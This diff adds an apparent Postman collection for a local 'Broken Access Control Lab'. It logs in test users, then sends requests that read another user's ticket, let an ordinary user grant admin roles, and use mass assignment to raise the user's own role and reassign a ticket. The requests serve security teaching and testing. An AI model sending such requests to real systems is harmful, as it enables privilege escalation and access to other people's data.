@@ -1,0 +1,107 @@
+{
+  "info": {
+    "name": "Broken Access Control Lab",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "variable": [
+    { "key": "base_url", "value": "http://localhost:8000" },
+    { "key": "user_a_token", "value": "" },
+    { "key": "user_b_token", "value": "" },
+    { "key": "staff_1_token", "value": "" },
+    { "key": "admin_1_token", "value": "" }
+  ],
+  "item": [
+    {
+      "name": "Login User A",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "url": "{{base_url}}/api/v1/login",
+        "body": { "mode": "raw", "raw": "{\"email\":\"user_a@example.test\",\"password\":\"Password123!\"}" }
+      },
+      "event": [{ "listen": "test", "script": { "exec": ["pm.environment.set('user_a_token', pm.response.json().token);"] } }]
+    },
+    {
+      "name": "Login User B",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "url": "{{base_url}}/api/v1/login",
+        "body": { "mode": "raw", "raw": "{\"email\":\"user_b@example.test\",\"password\":\"Password123!\"}" }
+      },
+      "event": [{ "listen": "test", "script": { "exec": ["pm.environment.set('user_b_token', pm.response.json().token);"] } }]
+    },
+    {
+      "name": "Login Staff 1",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "url": "{{base_url}}/api/v1/login",
+        "body": { "mode": "raw", "raw": "{\"email\":\"staff_1@example.test\",\"password\":\"Password123!\"}" }
+      },
+      "event": [{ "listen": "test", "script": { "exec": ["pm.environment.set('staff_1_token', pm.response.json().token);"] } }]
+    },
+    {
+      "name": "Login Admin 1",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "url": "{{base_url}}/api/v1/login",
+        "body": { "mode": "raw", "raw": "{\"email\":\"admin_1@example.test\",\"password\":\"Password123!\"}" }
+      },
+      "event": [{ "listen": "test", "script": { "exec": ["pm.environment.set('admin_1_token', pm.response.json().token);"] } }]
+    },
+    {
+      "name": "Me",
+      "request": {
+        "method": "GET",
+        "header": [{ "key": "Authorization", "value": "Bearer {{user_a_token}}" }],
+        "url": "{{base_url}}/api/v1/me"
+      }
+    },
+    {
+      "name": "BOLA Ticket 102",
+      "request": {
+        "method": "GET",
+        "header": [{ "key": "Authorization", "value": "Bearer {{user_a_token}}" }],
+        "url": "{{base_url}}/api/v1/tickets/102"
+      }
+    },
+    {
+      "name": "BFLA Change User B Role",
+      "request": {
+        "method": "PATCH",
+        "header": [
+          { "key": "Authorization", "value": "Bearer {{user_a_token}}" },
+          { "key": "Content-Type", "value": "application/json" }
+        ],
+        "url": "{{base_url}}/api/v1/admin/users/2/role",
+        "body": { "mode": "raw", "raw": "{\"role\":\"admin\"}" }
+      }
+    },
+    {
+      "name": "Mass Assignment Me",
+      "request": {
+        "method": "PUT",
+        "header": [
+          { "key": "Authorization", "value": "Bearer {{user_a_token}}" },
+          { "key": "Content-Type", "value": "application/json" }
+        ],
+        "url": "{{base_url}}/api/v1/me",
+        "body": { "mode": "raw", "raw": "{\"role\":\"admin\",\"account_status\":\"inactive\"}" }
+      }
+    },
+    {
+      "name": "Object Property Manipulation Ticket",
+      "request": {
+        "method": "PUT",
+        "header": [
+          { "key": "Authorization", "value": "Bearer {{user_a_token}}" },
+          { "key": "Content-Type", "value": "application/json" }
+        ],
+        "url": "{{base_url}}/api/v1/tickets/101",
+        "body": { "mode": "raw", "raw": "{\"owner_id\":2,\"assigned_staff_id\":3,\"status\":\"closed\"}" }
+      }
+    }
+  ]
+}
